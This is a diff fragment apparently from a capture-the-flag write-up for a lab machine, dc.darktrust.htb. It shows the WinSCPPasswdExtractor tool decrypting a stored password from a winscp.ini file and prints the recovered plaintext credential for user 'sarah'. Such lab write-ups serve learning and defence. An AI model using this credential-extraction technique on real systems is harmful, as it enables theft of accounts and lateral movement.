@@ -245,3 +245,30 @@ Password=A35C7F5C2F3D2E3D34383F72383D2E37282E292F287234283E3914061B25313F10370D3
 
 At the top of the `.ini` file there is an encrypted password
 
+```python
+❯❯❯ WinSCPPasswdExtractor --path ./winscp.ini 
+
+ __          ___        _____  _____ _____  _____                          _ ______      _                  _             
+ \ \        / (_)      / ____|/ ____|  __ \|  __ \                        | |  ____|    | |                | |            
+  \ \  /\  / / _ _ __ | (___ | |    | |__) | |__) |_ _ ___ _____      ____| | |__  __  _| |_ _ __ __ _  ___| |_ ___  _ __ 
+   \ \/  \/ / | | '_ \ \___ \| |    |  ___/|  ___/ _` / __/ __\ \ /\ / / _` |  __| \ \/ / __| '__/ _` |/ __| __/ _ \| '__|
+    \  /\  /  | | | | |____) | |____| |    | |  | (_| \__ \__ \\ V  V / (_| | |____ >  <| |_| | | (_| | (__| || (_) | |   
+     \/  \/   |_|_| |_|_____/ \_____|_|    |_|   \__,_|___/___/ \_/\_/ \__,_|______/_/\_\\__|_|  \__,_|\___|\__\___/|_|   
+                                                                                                                                                                                                                                                                                           
+                        Extract WinSCP Credentials from any Windows System or winscp config file
+                                                    Made by NeffIsBack
+                                                      Version: 1.3.0
+
+Looking for WinSCP creds in ./winscp.ini...
+WinSCP.ini file found in ./winscp.ini. Extracting Credentials...
+[=======WinSCP.ini=======]
+=====Sessions\sarah@dc.darktrust.htb=====
+HostName: dc.darktrust.htb
+PortNumber: NO_PORT_FOUND
+UserName: sarah
+Password: eHZGymcLkQnN7!
+PublicKeyFile: NO_PUBLIC_KEY
+```
+
+Ill use this tool, simply by installing it with pipx and decoding the password
+
